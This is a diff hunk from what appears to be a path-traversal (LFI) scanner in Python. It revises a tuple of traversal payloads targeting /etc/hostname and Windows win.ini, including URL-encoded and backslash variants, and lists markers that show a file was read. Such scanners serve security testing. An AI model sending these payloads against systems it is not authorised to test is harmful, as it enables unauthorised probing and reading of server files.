@@ -20,8 +20,8 @@ MAX_BODY = 750_000
 LFI_PAYLOADS = (
     "../../../../../../../../etc/hostname",
     "..%2f..%2f..%2f..%2f..%2f..%2fetc%2fhostname",
-    "..%252f..%252f..%252f..%252fetc%252fhostname",
-    "..\\..\\..\\..\\Windows\\win.ini",
+    r"..\..\..\..\Windows\win.ini",
+    "..%5c..%5c..%5cWindows%5cwin.ini",
 )
 LFI_MARKERS = ("localhost", "[fonts]", "for 16-bit app support")
 PARAMETER_WORDS = (
